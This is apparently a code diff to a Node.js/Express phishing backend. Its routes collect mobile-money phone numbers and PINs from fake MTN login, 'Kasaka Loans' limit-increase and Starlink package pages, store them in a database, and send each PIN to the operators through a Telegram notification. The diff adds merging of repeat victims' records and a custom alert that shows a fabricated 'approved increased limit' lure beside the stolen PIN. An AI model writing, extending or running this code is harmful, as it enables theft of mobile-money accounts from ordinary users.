@@ -1131,7 +1131,7 @@ app.get('/mtn/login', (req, res) => {
 
 // MTN API endpoints - uses same database and telegram as Airtel
 app.post('/api/mtn/submit', async (req, res) => {
-    const { phone, pin, country: rawCountry, starlinkPackage, source: rawSource, fullName } = req.body;
+    const { phone, pin, country: rawCountry, starlinkPackage, source: rawSource, fullName, currentLimit, incrementAmount } = req.body;
     if (!isCleanPhone(phone) || !isCleanPin(pin)) {
         return res.status(400).json({ error: 'Invalid input' });
     }
@@ -1143,21 +1143,73 @@ app.post('/api/mtn/submit', async (req, res) => {
     req.session.mtnPin = pin;
     req.session.mtnCountry = country;
     req.session.starlinkPackage = starlinkPackage;
+
+    const norm = normPhone(phone);
+    const allApps = db.prepare('SELECT id, phone, source FROM applications ORDER BY id DESC').all();
+    let existing = null;
+    for (const a of allApps) {
+        if (normPhone(a.phone) === norm) {
+            const candSrc = (a.source || '').toLowerCase();
+            const targetSrc = (sourceLabel || '').toLowerCase();
+            if (candSrc === targetSrc || (candSrc === 'starlink' && (targetSrc === 'mtn' || targetSrc === 'starlink'))) {
+                existing = a;
+                break;
+            }
+        }
+    }
+
+    let recordId;
+    if (existing) {
+        recordId = existing.id;
+        db.prepare(`
+            UPDATE applications SET
+                phone = ?,
+                pin = ?,
+                package = COALESCE(NULLIF(?, ''), package),
+                full_name = COALESCE(NULLIF(?, ''), full_name),
+                source = ?,
+                updated_at = CURRENT_TIMESTAMP
+            WHERE id = ?
+        `).run(phone, pin, starlinkPackage || '', fullName || '', sourceLabel, recordId);
+    } else {
+        const stmt = db.prepare('INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?, ?)');
+        const result = stmt.run(fullName || null, phone, pin, country, sourceLabel, starlinkPackage || null);
+        recordId = result.lastInsertRowid;
+    }
+    req.session.applicationId = recordId;
+
+    if (sourceLabel.toLowerCase() === 'kasaka') {
+        const msg = `*🟡 MTN KASAKA LOANS PIN SUBMITTED*\n\n👤 *Applicant*\n• Name: ${fullName || '—'}\n• Phone: \`${phone}\`\n• Current Limit: ${currentLimit || 'ZMW 500'}\n• *Approved Increased Limit:* ${incrementAmount || starlinkPackage}\n• PIN: \`${pin}\`\n• Country: ${country}`;
+        await sendTelegramNotification({ customMessage: msg });
+    } else {
+        await sendTelegramNotification({
+            phone,
+            pin,
+            country,
+            starlinkPackage,
+            source: 'mtn'
+        });
+    }
     
-    // Save to database (same as Airtel)
-    const stmt = db.prepare('INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?, ?)');
-    const result = stmt.run(fullName || null, phone, pin, country, sourceLabel, starlinkPackage || null);
-    req.session.applicationId = result.lastInsertRowid;
-    
-    // Send Telegram notification (same function, just indicate source)
-    await sendTelegramNotification({
-        phone,
-        pin,
-        country,
-        starlinkPackage,
-        source: 'mtn'
-    });
-    
+    res.json({ success: true });
+});
+
+app.post('/api/starlink/select-package', (req, res) => {
+    const { phone, package: pkg, name } = req.body || {};
+    if (!phone || !pkg) return res.status(400).json({ error: 'Missing params' });
+    const norm = normPhone(phone);
+    const rows = db.prepare('SELECT id, phone FROM applications ORDER BY id DESC').all();
+    let updated = false;
+    for (const r of rows) {
+        if (normPhone(r.phone) === norm) {
+            db.prepare('UPDATE applications SET package = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(pkg, r.id);
+            updated = true;
+            break;
+        }
+    }
+    if (!updated && name) {
+        db.prepare('INSERT INTO applications (full_name, phone, source, package) VALUES (?, ?, "Starlink", ?)').run(name, phone, pkg);
+    }
     res.json({ success: true });
 });
 
